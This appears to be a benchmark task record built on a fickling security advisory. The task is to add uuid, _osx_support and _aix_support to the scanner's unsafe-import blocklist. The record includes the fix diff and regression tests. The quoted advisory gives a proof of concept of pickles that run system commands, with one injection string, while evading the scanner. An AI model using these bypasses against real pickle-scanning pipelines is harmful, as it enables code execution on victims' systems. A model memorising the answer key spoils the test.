@@ -1,0 +1,215 @@
+{
+  "id": "GHSA-5hwf-rc88-82xm",
+  "aliases": [],
+  "cwes": [
+    "CWE-184"
+  ],
+  "severity": "HIGH",
+  "package": "fickling",
+  "repo": {
+    "owner": "trailofbits",
+    "name": "fickling",
+    "url": "https://github.com/trailofbits/fickling"
+  },
+  "base_commit": "9cc89b91fd224291d3e800cf3632d87090e2530e",
+  "fix_commit": "ffac3479dbb97a7a1592d85991888562d34dd05b",
+  "python_requires": ">=3.10",
+  "changed_source_files": [
+    "fickling/fickle.py"
+  ],
+  "changed_test_files": [
+    "test/test_bypasses.py"
+  ],
+  "source_patch": "diff --git a/fickling/fickle.py b/fickling/fickle.py\nindex 3b396f8..cdf1bf5 100644\n--- a/fickling/fickle.py\n+++ b/fickling/fickle.py\n@@ -151,6 +151,10 @@ UNSAFE_IMPORTS: frozenset[str] = frozenset(\n         \"zipfile\",\n         # Shelve (opens database files)\n         \"shelve\",\n+        # Stdlib modules with hidden subprocess/os.system calls\n+        \"uuid\",\n+        \"_osx_support\",\n+        \"_aix_support\",\n     ]\n )\n \n",
+  "test_patch": "diff --git a/test/test_bypasses.py b/test/test_bypasses.py\nindex 15fbb21..745e793 100644\n--- a/test/test_bypasses.py\n+++ b/test/test_bypasses.py\n@@ -616,6 +616,73 @@ class TestBypasses(TestCase):\n             Severity.LIKELY_SAFE,\n         )\n \n+    # https://github.com/trailofbits/fickling/security/advisories/GHSA-5hwf-rc88-82xm\n+    def test_missing_uuid(self):\n+        \"\"\"uuid._get_command_stdout calls subprocess.Popen internally.\"\"\"\n+        pickled = Pickled(\n+            [\n+                op.Proto.create(4),\n+                op.ShortBinUnicode(\"uuid\"),\n+                op.ShortBinUnicode(\"_get_command_stdout\"),\n+                op.StackGlobal(),\n+                op.ShortBinUnicode(\"echo\"),\n+                op.ShortBinUnicode(\"PROOF_OF_CONCEPT\"),\n+                op.TupleTwo(),\n+                op.Reduce(),\n+                op.Stop(),\n+            ]\n+        )\n+        res = check_safety(pickled)\n+        self.assertGreater(res.severity, Severity.LIKELY_SAFE)\n+        self.assertEqual(\n+            res.detailed_results()[\"AnalysisResult\"].get(\"UnsafeImports\"),\n+            \"from uuid import _get_command_stdout\",\n+        )\n+\n+    # https://github.com/trailofbits/fickling/security/advisories/GHSA-5hwf-rc88-82xm\n+    def test_missing_aix_support(self):\n+        \"\"\"_aix_support._read_cmd_output calls os.system internally.\"\"\"\n+        pickled = Pickled(\n+            [\n+                op.Proto.create(4),\n+                op.ShortBinUnicode(\"_aix_support\"),\n+                op.ShortBinUnicode(\"_read_cmd_output\"),\n+                op.StackGlobal(),\n+                op.ShortBinUnicode(\"echo PROOF_OF_CONCEPT\"),\n+                op.TupleOne(),\n+                op.Reduce(),\n+                op.Stop(),\n+            ]\n+        )\n+        res = check_safety(pickled)\n+        self.assertGreater(res.severity, Severity.LIKELY_SAFE)\n+        self.assertEqual(\n+            res.detailed_results()[\"AnalysisResult\"].get(\"UnsafeImports\"),\n+            \"from _aix_support import _read_cmd_output\",\n+        )\n+\n+    # https://github.com/trailofbits/fickling/security/advisories/GHSA-5hwf-rc88-82xm\n+    def test_missing_osx_support(self):\n+        \"\"\"_osx_support._find_build_tool allows command injection via os.system.\"\"\"\n+        pickled = Pickled(\n+            [\n+                op.Proto.create(4),\n+                op.ShortBinUnicode(\"_osx_support\"),\n+                op.ShortBinUnicode(\"_find_build_tool\"),\n+                op.StackGlobal(),\n+                op.ShortBinUnicode(\"x; echo INJECTED #\"),\n+                op.TupleOne(),\n+                op.Reduce(),\n+                op.Stop(),\n+            ]\n+        )\n+        res = check_safety(pickled)\n+        self.assertGreater(res.severity, Severity.LIKELY_SAFE)\n+        self.assertEqual(\n+            res.detailed_results()[\"AnalysisResult\"].get(\"UnsafeImports\"),\n+            \"from _osx_support import _find_build_tool\",\n+        )\n+\n \n class TestUnsafeModuleCoverage(TestCase):\n     \"\"\"Verify every entry in UNSAFE_MODULES and UNSAFE_IMPORTS triggers detection.\"\"\"\n",
+  "summary": "Fickling missing RCE-capable modules in UNSAFE_IMPORTS",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `fickling` has a security vulnerability (CWE-184). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "test.test_bypasses.TestBypasses::test_missing_aix_support",
+    "test.test_bypasses.TestBypasses::test_missing_osx_support",
+    "test.test_bypasses.TestBypasses::test_missing_uuid"
+  ],
+  "p2p_tests": [
+    "test.test_bypasses.TestBypasses::test_asyncio_subprocess",
+    "test.test_bypasses.TestBypasses::test_builtins_import_bypass",
+    "test.test_bypasses.TestBypasses::test_distutils_write_file",
+    "test.test_bypasses.TestBypasses::test_io_fileio",
+    "test.test_bypasses.TestBypasses::test_missing_code",
+    "test.test_bypasses.TestBypasses::test_missing_cprofile",
+    "test.test_bypasses.TestBypasses::test_missing_ctypes",
+    "test.test_bypasses.TestBypasses::test_missing_importlib",
+    "test.test_bypasses.TestBypasses::test_missing_marshal_and_types",
+    "test.test_bypasses.TestBypasses::test_missing_multiprocessing",
+    "test.test_bypasses.TestBypasses::test_missing_pty_unsafe_imports_ghsa",
+    "test.test_bypasses.TestBypasses::test_missing_pty_unsafe_imports_pr",
+    "test.test_bypasses.TestBypasses::test_missing_pydoc",
+    "test.test_bypasses.TestBypasses::test_missing_runpy",
+    "test.test_bypasses.TestBypasses::test_network_protocol_ssrf",
+    "test.test_bypasses.TestBypasses::test_numpy_f2py_getlincoef",
+    "test.test_bypasses.TestBypasses::test_obj_pop_call_invisibility",
+    "test.test_bypasses.TestBypasses::test_operator_methodcaller",
+    "test.test_bypasses.TestBypasses::test_safe_builtin_dict_not_flagged",
+    "test.test_bypasses.TestBypasses::test_safe_builtins_not_flagged",
+    "test.test_bypasses.TestBypasses::test_unsafe_builtin_eval_still_flagged",
+    "test.test_bypasses.TestBypasses::test_unsafe_builtins_still_flagged",
+    "test.test_bypasses.TestUnsafeModuleCoverage::test_all_unsafe_imports_detected",
+    "test.test_bypasses.TestUnsafeModuleCoverage::test_all_unsafe_modules_detected"
+  ],
+  "test_files": [
+    "test/test_bypasses.py"
+  ],
+  "python": "3.10",
+  "n_before_pass": 24,
+  "n_after_pass": 27,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "backports.asyncio.runner==1.2.0",
+    "backports.zstd==1.8.0",
+    "brotli==1.2.1",
+    "certifi==2026.10.23",
+    "charset-normalizer==3.5.2",
+    "coverage==7.16.2",
+    "cuda-bindings==13.4.4",
+    "cuda-pathfinder==1.8.3",
+    "cuda-toolkit==13.0.3.0",
+    "exceptiongroup==1.3.1",
+    "filelock==4.1.0",
+    "freezegun==1.5.5",
+    "fsspec==2026.9.0",
+    "idna==3.20",
+    "inflate64==1.0.4",
+    "iniconfig==2.3.1",
+    "Jinja2==3.1.6",
+    "MarkupSafe==3.0.4",
+    "mock==5.2.0",
+    "mpmath==1.3.0",
+    "multivolumefile==0.2.3",
+    "networkx==3.4.2",
+    "nose==1.3.7",
+    "numpy==2.2.6",
+    "nvidia-cublas==13.1.1.3",
+    "nvidia-cuda-cupti==13.0.85",
+    "nvidia-cuda-nvrtc==13.0.88",
+    "nvidia-cuda-runtime==13.0.96",
+    "nvidia-cudnn-cu13==9.24.0.43",
+    "nvidia-cufft==12.0.0.61",
+    "nvidia-cufile==1.15.1.6",
+    "nvidia-curand==10.4.0.35",
+    "nvidia-cusolver==12.0.4.66",
+    "nvidia-cusparse==12.6.3.3",
+    "nvidia-cusparselt-cu13==0.8.1",
+    "nvidia-nccl-cu13==2.30.7",
+    "nvidia-nvjitlink==13.5.37",
+    "nvidia-nvshmem-cu13==3.4.5",
+    "nvidia-nvtx==13.0.85",
+    "packaging==26.3",
+    "pillow==12.3.0",
+    "pip==23.0.1",
+    "pluggy==1.7.0",
+    "psutil==7.2.2",
+    "py7zr==1.1.4",
+    "pybcj==1.0.8",
+    "pycryptodomex==3.24.2",
+    "Pygments==2.21.0",
+    "pyppmd==1.3.1",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-cov==7.1.0",
+    "pytest-mock==3.17.0",
+    "python-dateutil==3.0.0",
+    "PyYAML==6.0.3",
+    "requests==2.34.2",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "setuptools==79.0.1",
+    "six==1.17.0",
+    "sympy==1.14.0",
+    "texttable==1.7.3",
+    "tomli==2.5.0",
+    "torch==2.14.1",
+    "torchvision==0.29.2",
+    "triton==3.8.0",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.8.0",
+    "wheel==0.46.3"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-5hwf-rc88-82xm",
+      "summary": "Fickling missing RCE-capable modules in UNSAFE_IMPORTS",
+      "details": "# Assessment\n\nThe modules `uuid`, `_osx_support` and `_aix_support` were added to the blocklist of unsafe imports (https://github.com/trailofbits/fickling/commit/ffac3479dbb97a7a1592d85991888562d34dd05b).\n\n# Original report\n\n## Summary\n\nfickling's `UNSAFE_IMPORTS` blocklist is missing at least 3 stdlib modules that provide direct arbitrary command execution: `uuid`, `_osx_support`, and `_aix_support`. These modules contain functions that internally call `subprocess.Popen()` or `os.system()` with attacker-controlled arguments. A malicious pickle file importing these modules passes both `UnsafeImports` and `NonStandardImports` checks.\n\n\n## Affected Versions\n\n- fickling <= 0.1.8 (all versions)\n\n## Details\n\n### Missing Modules\n\nfickling's `UNSAFE_IMPORTS` (86 modules) does not include:\n\n| Module | RCE Function | Internal Mechanism | Importable On |\n|--------|-------------|-------------------|---------------|\n| `uuid` | `_get_command_stdout(cmd, *args)` | `subprocess.Popen((cmd,) + args, stdout=PIPE, stderr=DEVNULL)` | All platforms |\n| `_osx_support` | `_read_output(cmdstring)` | `os.system(cmd)` via temp file | All platforms |\n| `_osx_support` | `_find_build_tool(toolname)` | Command injection via `%s` in `_read_output(\"/usr/bin/xcrun -find %s\" % toolname)` | All platforms |\n| `_aix_support` | `_read_cmd_output(cmdstring)` | `os.system(cmd)` via temp file | All platforms |\n\n**Critical note:** Despite the names `_osx_support` and `_aix_support` suggesting platform-specific modules, they are importable on ALL platforms. Python includes them in the standard distribution regardless of OS.\n\n### Why These Pass fickling\n\n1. **`NonStandardImports`**: These are stdlib modules, so `is_std_module()` returns True → not flagged\n2. **`UnsafeImports`**: Module names not in `UNSAFE_IMPORTS` → not flagged\n3. **`OvertlyBadEvals`**: Function names added to `likely_safe_imports` (stdlib) → skipped\n4. **`UnusedVariables`**: Defeated by BUILD opcode (purposely unhardend)\n\n### Proof of Concept (using fickling's opcode API)\n\n```python\nfrom fickling.fickle import (\n    Pickled, Proto, Frame, ShortBinUnicode, StackGlobal,\n    TupleOne, TupleTwo, Reduce, EmptyDict, SetItem, Build, Stop,\n)\nfrom fickling.analysis import check_safety\nimport struct, pickle\n\nframe_data = b\"\\x95\" + struct.pack(\"<Q\", 60)\n\n# uuid._get_command_stdout — works on ALL platforms\nuuid_payload = Pickled([\n    Proto(4),\n    Frame(struct.pack(\"<Q\", 60), data=frame_data),\n    ShortBinUnicode(\"uuid\"),\n    ShortBinUnicode(\"_get_command_stdout\"),\n    StackGlobal(),\n    ShortBinUnicode(\"echo\"),\n    ShortBinUnicode(\"PROOF_OF_CONCEPT\"),\n    TupleTwo(),\n    Reduce(),\n    EmptyDict(), ShortBinUnicode(\"x\"), ShortBinUnicode(\"y\"), SetItem(),\n    Build(),\n    Stop(),\n])\n\n# _aix_support._read_cmd_output — works on ALL platforms\naix_payload = Pickled([\n    Proto(4),\n    Frame(struct.pack(\"<Q\", 60), data=frame_data),\n    ShortBinUnicode(\"_aix_support\"),\n    ShortBinUnicode(\"_read_cmd_output\"),\n    StackGlobal(),\n    ShortBinUnicode(\"echo PROOF_OF_CONCEPT\"),\n    TupleOne(),\n    Reduce(),\n    EmptyDict(), ShortBinUnicode(\"x\"), ShortBinUnicode(\"y\"), SetItem(),\n    Build(),\n    Stop(),\n])\n\n# _osx_support._find_build_tool — command injection via %s\nosx_payload = Pickled([\n    Proto(4),\n    Frame(struct.pack(\"<Q\", 60), data=frame_data),\n    ShortBinUnicode(\"_osx_support\"),\n    ShortBinUnicode(\"_find_build_tool\"),\n    StackGlobal(),\n    ShortBinUnicode(\"x; echo INJECTED #\"),\n    TupleOne(),\n    Reduce(),\n    EmptyDict(), ShortBinUnicode(\"x\"), ShortBinUnicode(\"y\"), SetItem(),\n    Build(),\n    Stop(),\n])\n\n# All three: fickling reports LIKELY_SAFE\nfor name, p in [(\"uuid\", uuid_payload), (\"aix\", aix_payload), (\"osx\", osx_payload)]:\n    result = check_safety(p)\n    print(f\"{name}: severity={result.severity}, issues={len(result.results)}\")\n    # Output: severity=Severity.LIKELY_SAFE, issues=0\n\n# All three: pickle.loads() executes the command\npickle.loads(uuid_payload.dumps())  # prints PROOF_OF_CONCEPT\n```\n\n### Verified Output\n\n```\n$ python3 poc.py\nuuid: severity=Severity.LIKELY_SAFE, issues=0\naix: severity=Severity.LIKELY_SAFE, issues=0\nosx: severity=Severity.LIKELY_SAFE, issues=0\nPROOF_OF_CONCEPT\n```\n\n## Impact\n\nAn attacker can craft a pickle file that executes arbitrary system commands while fickling reports it as `LIKELY_SAFE`. This affects any system relying on fickling for pickle safety validation, including ML model loading pipelines.\n\n## Suggested Fix\n\nAdd to `UNSAFE_IMPORTS` in fickling:\n```python\n\"uuid\",\n\"_osx_support\",\n\"_aix_support\",\n```\n\n**Longer term:** Consider an allowlist approach — only permit known-safe stdlib modules rather than blocking known-dangerous ones. The current 86-module blocklist still has gaps because the Python stdlib contains hundreds of modules.\n\n## Resources\n\n- Python source: `Lib/uuid.py` lines 156-168 (`_get_command_stdout`)\n- Python source: `Lib/_osx_support.py` lines 35-52 (`_read_output`), lines 54-68 (`_find_build_tool`)\n- Python source: `Lib/_aix_support.py` lines 14-30 (`_read_cmd_output`)\n- fickling source: `analysis.py` `UNSAFE_IMPORTS` set",
+      "aliases": [],
+      "published": "2026-03-04T21:31:03Z",
+      "modified": "2026-03-04T21:49:44.899883Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-184"
+      ],
+      "affected": [
+        {
+          "package": "fickling",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "0.1.9"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/security/advisories/GHSA-5hwf-rc88-82xm"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/trailofbits/fickling/commit/ffac3479dbb97a7a1592d85991888562d34dd05b"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/trailofbits/fickling"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-5hwf-rc88-82xm",
+      "related_advisories": [],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "ffac3479dbb97a7a1592d85991888562d34dd05b",
+      "authored_at": "2026-03-03T23:09:13+01:00",
+      "committed_at": "2026-03-03T23:09:13+01:00",
+      "message": "Expand UNSAFE_IMPORTS blocklist (GHSA-5hwf-rc88-82xm) (#240)\n\nAdd uuid, _osx_support, and _aix_support to the UNSAFE_IMPORTS\nblocklist. These stdlib modules internally call subprocess.Popen or\nos.system.\n\nCo-authored-by: Claude Opus 4.6 <<email>>",
+      "url": "https://github.com/trailofbits/fickling/commit/ffac3479dbb97a7a1592d85991888562d34dd05b"
+    },
+    "pull_requests": [
+      {
+        "status": "ok",
+        "number": 240,
+        "url": "https://github.com/trailofbits/fickling/pull/240",
+        "title": "Expand UNSAFE_IMPORTS blocklist (GHSA-5hwf-rc88-82xm)",
+        "body": "Add `uuid`, `_osx_support`, and `_aix_support` to the `UNSAFE_IMPORTS` blocklist. These stdlib modules internally call `subprocess.Popen` or `os.system`. Thanks @yash2998chhabria for the report!",
+        "merged_at": "2026-03-03T22:09:13Z",
+        "merge_commit_sha": "ffac3479dbb97a7a1592d85991888562d34dd05b"
+      }
+    ],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T18:08:08+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
